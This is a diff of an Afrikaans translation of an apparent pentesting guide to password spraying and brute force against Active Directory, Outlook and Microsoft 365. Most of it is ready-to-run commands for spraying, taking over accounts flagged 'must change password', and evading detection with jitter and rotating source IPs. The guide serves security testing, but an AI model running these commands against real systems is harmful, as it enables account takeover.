@@ -1,20 +1,21 @@
-# Password Spraying / Brute Force
+# <span class="translation-source-anchor" id="password-spraying--brute-force"></span>Wagwoordbespuiting / Brute Force
 
 {{#include ../../banners/hacktricks-training.md}}
 
 
-## **Password Spraying**
+## <span class="translation-source-anchor" id="password-spraying"></span>**Wagwoordbespuiting**
 
-Sodra jy verskeie **geldige gebruikersname** gevind het, kan jy die **mees algemene wagwoorde** (hou die password policy van die omgewing in gedagte) met elkeen van die ontdekte gebruikers probeer.\
+Sodra jy verskeie **geldige gebruikersname** gevind het, kan jy die **mees algemene wagwoorde** (hou die wagwoordbeleid van die omgewing in gedagte) met elkeen van die ontdekte gebruikers probeer.\
 By **verstek** is die **minimum** **wagwoord** **lengte** **7**.
 
 Lyste van algemene gebruikersname kan ook nuttig wees: [https://github.com/insidetrust/statistically-likely-usernames](https://github.com/insidetrust/statistically-likely-usernames)
 
 Let daarop dat jy **sommige rekeninge kan sluit as jy verskeie verkeerde wagwoorde probeer** (by verstek meer as 10).
 
-### Kry password policy
+### <span class="translation-source-anchor" id="kry-password-policy"></span><span class="translation-source-anchor" id="get-password-policy"></span>Kry wagwoordbeleid
 
-As jy sommige gebruikerbewyse of ’n shell as ’n domain user het, kan jy die password policy **verkry met**:
+As jy sekere gebruikerbewyse of ’n shell as ’n domeingebruiker het, kan jy **die wagwoordbeleid kry met**:
+
 ```bash
 # From Linux
 crackmapexec <IP> -u 'user' -p 'password' --pass-pol
@@ -31,23 +32,27 @@ net accounts
 
 (Get-DomainPolicy)."SystemAccess" #From powerview
 ```
-### Exploitation vanaf Linux (of almal)
 
-- Using **crackmapexec:**
+### <span class="translation-source-anchor" id="exploitation-vanaf-linux-of-almal"></span><span class="translation-source-anchor" id="exploitation-from-linux-or-all"></span>Uitbuiting vanaf Linux (of almal)
+
+- Gebruik **crackmapexec:**
+
 ```bash
 crackmapexec smb <IP> -u users.txt -p passwords.txt
 # Local Auth Spray (once you found some local admin pass or hash)
 ## --local-auth flag indicate to only try 1 time per machine
 crackmapexec smb --local-auth 10.10.10.10/23 -u administrator -H 10298e182387f9cab376ecd08491764a0 | grep +
 ```
-- Gebruik van **NetExec (CME successor)** vir geteikende, low-noise spraying oor SMB/WinRM:
+
+- Gebruik **NetExec (CME successor)** vir geteikende wagwoordbespuiting met min geraas oor SMB/WinRM:
+
 ```bash
 # Optional: generate a hosts entry to ensure Kerberos FQDN resolution
 netexec smb <DC_IP> --generate-hosts-file hosts && cat hosts /etc/hosts | sudo sponge /etc/hosts
 
 # Spray a single candidate password against harvested users over SMB
 netexec smb <DC_FQDN> -u users.txt -p 'Password123!' \
---continue-on-success --no-bruteforce --shares
+  --continue-on-success --no-bruteforce --shares
 
 # Validate a hit over WinRM (or use SMB exec methods)
 netexec winrm <DC_FQDN> -u <username> -p 'Password123!' -x "whoami"
@@ -55,36 +60,46 @@ netexec winrm <DC_FQDN> -u <username> -p 'Password123!' -x "whoami"
 # Tip: sync your clock before Kerberos-based auth to avoid skew issues
 sudo ntpdate <DC_FQDN>
 ```
+
 - Deur [**kerbrute**](https://github.com/ropnop/kerbrute) (Go) te gebruik
+
 ```bash
 # Password Spraying
 ./kerbrute_linux_amd64 passwordspray -d lab.ropnop.com [--dc 10.10.10.10] domain_users.txt Password123
 # Brute-Force
 ./kerbrute_linux_amd64 bruteuser -d lab.ropnop.com [--dc 10.10.10.10] passwords.lst thoffman
 ```
+
 - [**spray**](https://github.com/Greenwolf/Spray) _**(jy kan die aantal pogings aandui om rekeninguitsluitings te vermy):**_<sup>[[3]](#references)</sup>
+
 ```bash
 spray.sh -smb <targetIP> <usernameList> <passwordList> <AttemptsPerLockoutPeriod> <LockoutPeriodInMinutes> <DOMAIN>
 ```
-- Deur [**kerbrute**](https://github.com/TarlogicSecurity/kerbrute) (python) te gebruik - NIE AANBEVEEL NIE, WERK SOMS NIE<sup>[[2]](#references)</sup>
+
+- Gebruik [**kerbrute**](https://github.com/TarlogicSecurity/kerbrute) (python) - NIE AANBEVEEL NIE, WERK SOMS NIE<sup>[[2]](#references)</sup>
+
 ```bash
 python kerbrute.py -domain jurassic.park -users users.txt -passwords passwords.txt -outputfile jurassic_passwords.txt
 python kerbrute.py -domain jurassic.park -users users.txt -password Password123 -outputfile jurassic_passwords.txt
 ```
+
 - Met die `scanner/smb/smb_login`-module van **Metasploit**:
 
-![Password Spraying - Brute-Force: With the scanner/smb/smb login module of Metasploit](<../../images/image (745).png>)
+![Wagwoordbespuiting - Brute-force: Met die scanner/smb/smb login-module van Metasploit](<../../images/image (745).png>)
 
-- Deur **rpcclient** te gebruik:<sup>[[6]](#references)</sup>
+- Met behulp van **rpcclient**:<sup>[[6]](#references)</sup>
+
 ```bash
 # https://www.blackhillsinfosec.com/password-spraying-other-fun-with-rpcclient/
 for u in $(cat users.txt); do
-rpcclient -U "$u%Welcome1" -c "getusername;quit" 10.10.10.10 | grep Authority;
+    rpcclient -U "$u%Welcome1" -c "getusername;quit" 10.10.10.10 | grep Authority;
 done
 ```
-#### Vanaf Windows
 
-- Met ’n [Rubeus](https://github.com/Zer1t0/Rubeus)-weergawe met brute module:
+#### <span class="translation-source-anchor" id="from-windows"></span>Vanaf Windows
+
+- Met ’n weergawe van [Rubeus](https://github.com/Zer1t0/Rubeus) met die brute-module:
+
 ```bash
 # with a list of users
 .\Rubeus.exe brute /users:<users_file> /passwords:<passwords_file> /domain:<domain_name> /outfile:<output_file>
@@ -92,34 +107,44 @@ done
 # check passwords for all users in current domain
 .\Rubeus.exe brute /passwords:<passwords_file> /outfile:<output_file>
 ```
-- Met [**Invoke-DomainPasswordSpray**](https://github.com/dafthack/DomainPasswordSpray/blob/master/DomainPasswordSpray.ps1) (Dit kan by verstek gebruikers uit die domein genereer en sal die wagwoordbeleid uit die domein verkry en pogings daarvolgens beperk):<sup>[[4]](#references)</sup>
+
+- Met [**Invoke-DomainPasswordSpray**](https://github.com/dafthack/DomainPasswordSpray/blob/master/DomainPasswordSpray.ps1) (Dit kan by verstek gebruikers uit die domein genereer, die wagwoordbeleid van die domein verkry en pogings daarvolgens beperk):<sup>[[4]](#references)</sup>
+
 ```bash
 Invoke-DomainPasswordSpray -UserList .\users.txt -Password 123456 -Verbose
 ```
+
 - Met [**Invoke-SprayEmptyPassword.ps1**](https://github.com/S3cur3Th1sSh1t/Creds/blob/master/PowershellScripts/Invoke-SprayEmptyPassword.ps1)
+
 ```
 Invoke-SprayEmptyPassword
 ```
-### Identifiseer en Neem "Password must change at next logon"-rekeninge oor (SAMR)
 
-'n Low-noise-tegniek is om 'n benign/empty password te spray en rekeninge te identifiseer wat STATUS_PASSWORD_MUST_CHANGE terugstuur, wat aandui dat die password geforseerd verval het en verander kan word sonder om die ou een te ken.<sup>[[9]](#references)[[10]](#references)</sup>
+### <span class="translation-source-anchor" id="identifiseer-en-neem-password-must-change-at-next-logon-rekeninge-oor-samr"></span><span class="translation-source-anchor" id="identify-and-take-over-password-must-change-at-next-logon-accounts-samr"></span>Identifiseer en neem rekeninge oor wat “Wagwoord moet by volgende aanmelding verander word” aandui (SAMR)
 
-Werksvloei:
-- Enumerate users (RID brute via SAMR) om die doelwitlys op te stel:
+’n Lae-geraas-tegniek is om ’n onskadelike/leë wagwoord te spuit en rekeninge op te spoor wat STATUS_PASSWORD_MUST_CHANGE teruggee, wat aandui dat die wagwoord verpligtend verval het en verander kan word sonder om die ou een te ken.<sup>[[9]](#references)[[10]](#references)</sup>
+
+Werkvloei:
+- Lys gebruikers (RID-bruteeraanval via SAMR) om die teikenlys saam te stel:
 
 {{#ref}}
 ../../network-services-pentesting/pentesting-smb/rpcclient-enumeration.md
 {{#endref}}
+
 ```bash
 # NetExec (null/guest) + RID brute to harvest users
 netexec smb <dc_fqdn> -u '' -p '' --rid-brute | awk -F'\\\\| ' '/SidTypeUser/ {print $3}' > users.txt
 ```
-- Spray ’n leë wagwoord en gaan voort met treffers om rekeninge vas te lê wat dit by die volgende aanmelding moet verander:
+
+- Spuit ’n leë wagwoord en gaan voort met treffers om rekeninge vas te lê wat by die volgende aanmelding moet verander:
+
 ```bash
 # Will show valid, lockout, and STATUS_PASSWORD_MUST_CHANGE among results
 netexec smb <DC.FQDN> -u users.txt -p '' --continue-on-success
 ```
-- Verander die wagwoord vir elke treffer oor SAMR met NetExec se module (geen ou wagwoord word benodig wanneer "must change" gestel is):
+
+- Verander vir elke treffer die wagwoord via SAMR met NetExec se module (geen ou wagwoord nodig wanneer "must change" gestel is):
+
 ```bash
 # Strong complexity to satisfy policy
 env NEWPASS='P@ssw0rd!2025#' ; \
@@ -128,27 +153,31 @@ netexec smb <DC.FQDN> -u <User> -p '' -M change-password -o NEWPASS="$NEWPASS"
 # Validate and retrieve domain password policy with the new creds
 netexec smb <DC.FQDN> -u <User> -p "$NEWPASS" --pass-pol
 ```
-Operasionele notas:
-- Maak seker dat jou host se klok met die DC gesinchroniseer is voordat jy Kerberos-gebaseerde operasies uitvoer: `sudo ntpdate <dc_fqdn>`.
-- ’n [+] sonder (Pwn3d!) in sommige modules (bv. RDP/WinRM) beteken dat die creds geldig is, maar dat die account nie interaktiewe logon-regte het nie.
 
-## Brute Force
+Operasionele notas:
+- Maak seker dat jou gasheer se klok met die DC gesinchroniseer is voor Kerberos-gebaseerde bewerkings: `sudo ntpdate <dc_fqdn>`.
+- ’n [+] sonder (Pwn3d!) in sommige modules (bv. RDP/WinRM) beteken dat die aanmeldbewyse geldig is, maar dat die rekening nie interaktiewe aanmeldregte het nie.
+
+## <span class="translation-source-anchor" id="brute-force"></span>Brute force-aanvalle
+
 ```bash
 legba kerberos --target 127.0.0.1 --username admin --password wordlists/passwords.txt --kerberos-realm example.org
 ```
-### Kerberos pre-auth spraying met LDAP-teikening en PSO-bewuste throttling (SpearSpray)
 
-Kerberos pre-auth-gebaseerde spraying verminder geraas in vergelyking met SMB/NTLM/LDAP bind-pogings en pas beter by AD lockout-beleide. SpearSpray kombineer LDAP-gedrewe teikening, ’n patroon-enjin en beleidsbewustheid (domeinbeleid + PSO’s + badPwdCount-buffer) om presies en veilig te spray. Dit kan ook gekompromitteerde principals in Neo4j merk vir BloodHound-pathing.<sup>[[1]](#references)</sup>
+### <span class="translation-source-anchor" id="kerberos-pre-auth-spraying-met-ldap-teikening-en-pso-bewuste-throttling-spearspray"></span><span class="translation-source-anchor" id="kerberos-pre-auth-spraying-with-ldap-targeting-and-pso-aware-throttling-spearspray"></span>Kerberos-pre-auth-sproei met LDAP-teikening en PSO-bewuste beperking (SpearSpray)
 
-Belangrike idees:
-- LDAP-gebruikersontdekking met paging en LDAPS-ondersteuning, opsioneel met pasgemaakte LDAP-filters.
-- Domein-lockout-beleid + PSO-bewuste filtering om ’n konfigureerbare pogingbuffer (threshold) te behou en te voorkom dat gebruikers gelock word.
-- Kerberos pre-auth-validering met vinnige gssapi-bindings (genereer 4768/4771 op DC’s in plaas van 4625).
-- Patroongebaseerde, per-gebruiker-wagwoordgenerering met veranderlikes soos name en temporale waardes wat van elke gebruiker se pwdLastSet afgelei word.
-- Throughput-beheer met threads, jitter en maksimum requests per sekonde.
-- Opsionele Neo4j-integrasie om owned users vir BloodHound te merk.
+Kerberos-pre-auth-gebaseerde sproeiwerk verminder geraas teenoor SMB/NTLM/LDAP-bindpogings en stem beter ooreen met AD-rekeninguitsluitbeleide. SpearSpray kombineer LDAP-gedrewe teikening, ’n patroon-enjin en beleidsbewustheid (domeinbeleid + PSO’s + ’n badPwdCount-buffer) om presies en veilig te sproei. Dit kan ook gekompromitteerde principals in Neo4j merk vir BloodHound-padbeplanning.<sup>[[1]](#references)</sup>
 
-Basiese gebruik en discovery:
+Sleutelidees:
+- LDAP-gebruikerontdekking met paginering en LDAPS-ondersteuning, met die opsie om pasgemaakte LDAP-filters te gebruik.
+- Domeinuitsluitbeleid + PSO-bewuste filtering om ’n konfigureerbare pogingsbuffer (drempel) oor te laat en te voorkom dat gebruikers uitgesluit word.
+- Kerberos-pre-auth-validering met vinnige gssapi-bindings (genereer 4768/4771 op DC’s in plaas van 4625).
+- Patroongebaseerde, per-gebruiker wagwoordgenerering met veranderlikes soos name en tydelike waardes wat van elke gebruiker se pwdLastSet afgelei word.
+- Deursetbeheer met drade, jitter en maksimum versoeke per sekonde.
+- Opsionele Neo4j-integrasie om gebruikers wat jy besit vir BloodHound te merk.
+
+Basiese gebruik en ontdekking:
+
 ```bash
 # List available pattern variables
 spearspray -l
@@ -159,16 +188,20 @@ spearspray -u pentester -p Password123 -d fabrikam.local -dc dc01.fabrikam.local
 # LDAPS (TCP/636)
 spearspray -u pentester -p Password123 -d fabrikam.local -dc dc01.fabrikam.local --ssl
 ```
-Teiken- en patroonbeheer:
+
+Teikenkeuse en patroonbeheer:
+
 ```bash
 # Custom LDAP filter (e.g., target specific OU/attributes)
 spearspray -u pentester -p Password123 -d fabrikam.local -dc dc01.fabrikam.local \
--q "(&(objectCategory=person)(objectClass=user)(department=IT))"
+  -q "(&(objectCategory=person)(objectClass=user)(department=IT))"
 
 # Use separators/suffixes and an org token consumed by patterns via {separator}/{suffix}/{extra}
 spearspray -u pentester -p Password123 -d fabrikam.local -dc dc01.fabrikam.local -sep @-_ -suf !? -x ACME
 ```
+
 Stealth- en veiligheidskontroles:
+
 ```bash
 # Control concurrency, add jitter, and cap request rate
 spearspray -u pentester -p Password123 -d fabrikam.local -dc dc01.fabrikam.local -t 5 -j 3,5 --max-rps 10
@@ -176,11 +209,15 @@ spearspray -u pentester -p Password123 -d fabrikam.local -dc dc01.fabrikam.local
 # Leave N attempts in reserve before lockout (default threshold: 2)
 spearspray -u pentester -p Password123 -d fabrikam.local -dc dc01.fabrikam.local -thr 2
 ```
+
 Neo4j/BloodHound-verryking:
+
 ```bash
 spearspray -u pentester -p Password123 -d fabrikam.local -dc dc01.fabrikam.local -nu neo4j -np bloodhound --uri bolt://localhost:7687
 ```
-Oorsig van patroonstelsel (patterns.txt):
+
+Oorsig van die patroonstelsel (patterns.txt):
+
 ```text
 # Example templates consuming per-user attributes and temporal context
 {name}{separator}{year}{suffix}
@@ -189,22 +226,22 @@ Oorsig van patroonstelsel (patterns.txt):
 {samaccountname}
 {extra}{separator}{year}{suffix}
 ```
+
 Beskikbare veranderlikes sluit in:
 - {name}, {samaccountname}
-- Temporale data vanaf elke gebruiker se pwdLastSet (of whenCreated): {year}, {short_year}, {month_number}, {month_en}, {season_en}
+- Tydswaardes van elke gebruiker se pwdLastSet (of whenCreated): {year}, {short_year}, {month_number}, {month_en}, {season_en}
 - Samestellingshelpers en organisasietoken: {separator}, {suffix}, {extra}
 
 Operasionele notas:
+- Verkies navrae aan die PDC-emulator met -dc om die mees gesaghebbende badPwdCount- en beleidsverwante inligting te lees.
+- badPwdCount-terugstellings word by die volgende poging ná die waarnemingsvenster geaktiveer; gebruik die drempel en tydsberekening om veilig te bly.
+- Kerberos-voorafverifikasiepogings verskyn as 4768/4771 in DC-telemetrie; gebruik willekeurige vertragings en koersbeperking om onopvallend in te meng.
 
-- Verkies om die PDC-emulator met -dc te raadpleeg om die mees gesaghebbende badPwdCount en beleidverwante inligting te lees.
-- badPwdCount-terugstellings word deur die volgende poging ná die waarnemingsvenster geaktiveer; gebruik die drempel en tydsberekening om veilig te bly.
-- Kerberos pre-auth-pogings verskyn as 4768/4771 in DC-telemetrie; gebruik jitter en tempo-beperking om onopvallend in te meng.
-
-> Wenke: SpearSpray se verstek LDAP-bladsygrootte is 200; pas dit met -lps aan soos nodig.
+> Wenk: SpearSpray se verstek LDAP-bladsygrootte is 200; pas dit met -lps aan soos nodig.
 
 ## Outlook Web Access
 
-Daar is verskeie tools vir p**assword spraying outlook**.
+Daar is verskeie nutsmiddels om **wagwoorde teen Outlook te bespuit**.
 
 - Met [MSF Owa_login](https://www.rapid7.com/db/modules/auxiliary/scanner/http/owa_login/)
 - met [MSF Owa_ews_login](https://www.rapid7.com/db/modules/auxiliary/scanner/http/owa_ews_login/)
@@ -212,57 +249,65 @@ Daar is verskeie tools vir p**assword spraying outlook**.
 - Met [DomainPasswordSpray](https://github.com/dafthack/DomainPasswordSpray) (Powershell)
 - Met [MailSniper](https://github.com/dafthack/MailSniper) (Powershell)
 
-Om enige van hierdie tools te gebruik, benodig jy ’n gebruikerslys en ’n password / ’n klein lys passwords om te spray.
+Om enige van hierdie nutsmiddels te gebruik, het jy ’n gebruikerslys en ’n wagwoord / ’n klein lys wagwoorde nodig om te bespuit.
+
 ```bash
 ./ruler-linux64 --domain reel2.htb -k brute --users users.txt --passwords passwords.txt --delay 0 --verbose
-[x] Failed: larsson:Summer2020
-[x] Failed: cube0x0:Summer2020
-[x] Failed: a.admin:Summer2020
-[x] Failed: c.cube:Summer2020
-[+] Success: s.svensson:Summer2020
+    [x] Failed: larsson:Summer2020
+    [x] Failed: cube0x0:Summer2020
+    [x] Failed: a.admin:Summer2020
+    [x] Failed: c.cube:Summer2020
+    [+] Success: s.svensson:Summer2020
 ```
+
 ## Microsoft 365 / Entra ID
 
-Vir cloud spraying, identifiseer eers of die tenant **managed**, **federated** of **hybrid** is, omdat die endpoint en die lockout-gedrag van on-prem AD kan verskil. In Microsoft Entra verander **Smart Lockout** hoe herhaalde raaiskote die lockout-begroting gebruik:<sup>[[7]](#references)</sup>
+Vir wolk-sproei moet jy eers bepaal of die tenant **managed**, **federated** of **hybrid** is, want die endpoint en die uitsluitgedrag kan verskil van dié van on-prem AD. In Microsoft Entra verander **Smart Lockout** hoe herhaalde raaiskote die uitsluitbegroting opgebruik:<sup>[[7]](#references)</sup>
 
-- Deur dieselfde **verkeerde wagwoord** te herhaal, word die lockout-teller nie verder verhoog nie, maar deur **nuwe kandidate** te probeer, word dit wel verhoog.
-- **Familiar** en **unfamiliar** liggings het **afsonderlike** tellers.
-- Tenants wat **pass-through authentication (PTA)** gebruik, trek nie voordeel uit die nasporing van hashes van verkeerde wagwoorde nie; behandel hulle dus meer soos klassieke lockout-sensitiewe teikens.
+- Deur **dieselfde verkeerde wagwoord** te herhaal, word die uitsluitingteller nie aanhoudend verhoog nie, maar deur **nuwe kandidate** te probeer, word dit wel verhoog.
+- **Bekende** en **onbekende** liggings het **afsonderlike** tellers.
+- Tenants wat **pass-through authentication (PTA)** gebruik, trek nie voordeel uit die nasporing van hashes van verkeerde wagwoorde nie; behandel hulle dus eerder soos klassieke teikens wat sensitief is vir uitsluiting.
 
-In die praktyk, spray **een wagwoord per rondte**, laat genoeg tyd tussen rondtes toe, en verkies tooling wat die tenant se werklike auth flow kan ontdek voordat dit raaiskote stuur.
+Spuit in die praktyk **een wagwoord per rondte**, laat genoeg tyd tussen rondtes, en verkies nutsmiddels wat die tenant se werklike verifikasiestroom kan ontdek voordat raaiskote gestuur word.
 
-- Met [**TREVORspray**](https://github.com/blacklanternsecurity/TREVORspray) kan jy die tenant recon, die `token_endpoint` ontdek, `msol`/`adfs`/`owa`/`okta` spray, en verkeer deur verskeie egress-IP's roteer:
+- Met [**TREVORspray**](https://github.com/blacklanternsecurity/TREVORspray) kan jy die tenant verken, die `token_endpoint` ontdek, `msol`/`adfs`/`owa`/`okta` spuit, en verkeer deur verskeie uitgaande IP-adresse roteer:
+
 ```bash
 # Enumerate tenant info, autodiscover, and the token endpoint
 trevorspray --recon corp.com
 
 # Spray against the discovered token endpoint with delay/jitter
 trevorspray -u users.txt -p 'Winter2025!' \
---url https://login.windows.net/<tenant-id>/oauth2/token \
---delay 5 --jitter 3 --lockout-delay 60
+  --url https://login.windows.net/<tenant-id>/oauth2/token \
+  --delay 5 --jitter 3 --lockout-delay 60
 
 # Round-robin between multiple SSH egress points
 trevorspray -u users.txt -p 'Winter2025!' \
---url https://login.windows.net/<tenant-id>/oauth2/token \
---ssh root@1.2.3.4 root@4.3.2.1 --delay 5
+  --url https://login.windows.net/<tenant-id>/oauth2/token \
+  --ssh root@1.2.3.4 root@4.3.2.1 --delay 5
 ```
-- Met [**Spray365**](https://github.com/MarkoH17/Spray365) kan jy vooraf ’n hervatbare **execution plan** opstel, die auth-volgorde randomiseer en ’n **minimum delay per user** afdwing om buite die lockout window te bly:
+
+- Met [**Spray365**](https://github.com/MarkoH17/Spray365) kan jy vooraf ’n hervatbare **uitvoeringsplan** opstel, die auth-volgorde ewekansig maak en ’n **minimum vertraging per gebruiker** afdwing om buite die uitsluitingsvenster te bly:
+
 ```bash
 # Generate a plan with shuffled auth order and a per-user minimum delay
 python3 spray365.py generate normal -ep plan.s365 -d corp.com \
--u users.txt -pf passwords.txt --delay 30 -mD 1800 \
--S -rUA
+  -u users.txt -pf passwords.txt --delay 30 -mD 1800 \
+  -S -rUA
 
 # Execute the plan and abort after observing several lockouts
 python3 spray365.py spray -ep plan.s365 -l 5
 ```
-- Met [**o365spray**](https://github.com/0xZDH/o365spray) kan jy die tenant valideer, gebruikers enumerateer met modules soos `onedrive`, en via `oauth2` of `adfs` spray terwyl jy **een poging per gebruiker** per uitsluitingsvenster handhaaf. As jy reeds ’n FireProx API het, gee dit met `--proxy-url` deur om die bron-IP’s te versprei:
+
+- Met [**o365spray**](https://github.com/0xZDH/o365spray) kan jy die tenant valideer, gebruikers opsom met modules soos `onedrive`, en via `oauth2` of `adfs` spray, terwyl jy **een poging per gebruiker** per uitsluitvenster hou. As jy reeds ’n FireProx API het, gee dit met `--proxy-url` deur om die bron-IP’s te versprei:
+
 ```bash
 o365spray --validate --domain corp.com
 o365spray --enum -U users.txt --domain corp.com --enum-module onedrive
 o365spray --spray -U valid.txt -P passwords.txt --count 1 --lockout 15 --domain corp.com
 ```
-Onlangse operator tradecraft het ook in die rigting van **distributed cloud spraying** beweeg. [**TeamFiltration**](https://github.com/Flangvik/TeamFiltration) ondersteun tydvensters, password shuffling, ADFS/M365 spraying en outomatiese post-auth exfiltration. Onlangse misbruik in die werklike wêreld het ook **Microsoft Teams API**-rekeningenumerasie en **AWS region rotation** gebruik om spray-golwe oor verskeie brongeografieë te versprei.<sup>[[8]](#references)</sup>
+
+Onlangse operateurstaktieke het ook begin fokus op **verspreide wolk-wagwoordbespuiting**. [**TeamFiltration**](https://github.com/Flangvik/TeamFiltration) ondersteun tydvensters, die vermenging van wagwoorde, ADFS/M365-wagwoordbespuiting en outomatiese data-eksfiltrasie ná verifikasie. Onlangse misbruik in die werklike wêreld het ook **Microsoft Teams API**-rekeningenumerasie en **AWS-streekrotasie** gebruik om spuitgolwe oor verskeie geografiese brongebiede te versprei.<sup>[[8]](#references)</sup>
 
 ## Google
 
@@ -274,17 +319,17 @@ Onlangse operator tradecraft het ook in die rigting van **distributed cloud spra
 - [https://github.com/Rhynorater/Okta-Password-Sprayer](https://github.com/Rhynorater/Okta-Password-Sprayer)
 - [https://github.com/knavesec/CredMaster](https://github.com/knavesec/CredMaster)
 
-## Verwysings
+## <span class="translation-source-anchor" id="references"></span>Verwysings
 
-- [1] [SpearSpray – Verbeter jou Active Directory Password Spraying met User Intelligence](https://github.com/sikumy/spearspray)
-- [2] [TarlogicSecurity/kerbrute – Kerberos bruteforcing met Impacket (Python)](https://github.com/TarlogicSecurity/kerbrute)
-- [3] [Spray – ’n Password Spraying-instrument vir Active Directory Credentials](https://github.com/Greenwolf/Spray)
-- [4] [Active Directory Password Spraying](https://ired.team/offensive-security-experiments/active-directory-kerberos-abuse/active-directory-password-spraying)
-- [5] [Password Spraying Outlook Web Access: Remote Shell](https://www.ired.team/offensive-security/initial-access/password-spraying-outlook-web-access-remote-shell)
-- [6] [Password Spraying en ander pret met RPCCLIENT](https://www.blackhillsinfosec.com/?p=5296)
-- [7] [Microsoft Entra smart lockout](https://learn.microsoft.com/en-us/entra/identity/authentication/howto-password-smart-lockout)
-- [8] [Proofpoint: Aanvallers loods TeamFiltration: Account Takeover-veldtog](https://www.proofpoint.com/us/blog/threat-insight/attackers-unleash-teamfiltration-account-takeover-campaign)
-- [9] [HTB Sendai – 0xdf: van spray na gMSA na DA/SYSTEM](https://0xdf.gitlab.io/2025/08/28/htb-sendai.html)
-- [10] [HTB: Baby — Anonymous LDAP → Password Spray → SeBackupPrivilege → Domain Admin](https://0xdf.gitlab.io/2025/09/19/htb-baby.html)
+- [1] [SpearSpray – Verbeter jou Active Directory-wagwoordbespuiting met gebruikersintelligensie](https://github.com/sikumy/spearspray)
+- [2] [TarlogicSecurity/kerbrute – Kerberos-bruteforsering met Impacket (Python)](https://github.com/TarlogicSecurity/kerbrute)
+- [3] [Spray – ’n Wagwoordbespuitingsnutsding vir Active Directory-bewyse](https://github.com/Greenwolf/Spray)
+- [4] [Active Directory-wagwoordbespuiting](https://ired.team/offensive-security-experiments/active-directory-kerberos-abuse/active-directory-password-spraying)
+- [5] [Wagwoordbespuiting van Outlook Web Access: afstandsdop](https://www.ired.team/offensive-security/initial-access/password-spraying-outlook-web-access-remote-shell)
+- [6] [Wagwoordbespuiting en ander pret met RPCCLIENT](https://www.blackhillsinfosec.com/?p=5296)
+- [7] [Microsoft Entra-slimsluiting](https://learn.microsoft.com/en-us/entra/identity/authentication/howto-password-smart-lockout)
+- [8] [Proofpoint: Aanvallers ontketen TeamFiltration: rekeningoornameveldtog](https://www.proofpoint.com/us/blog/threat-insight/attackers-unleash-teamfiltration-account-takeover-campaign)
+- [9] [HTB Sendai – 0xdf: van spuitaanval tot gMSA tot DA/SYSTEM](https://0xdf.gitlab.io/2025/08/28/htb-sendai.html)
+- [10] [HTB: Baby — Anonieme LDAP → Wagwoordbespuiting → SeBackupPrivilege → Domeinadministrateur](https://0xdf.gitlab.io/2025/09/19/htb-baby.html)
 
 {{#include ../../banners/hacktricks-training.md}}
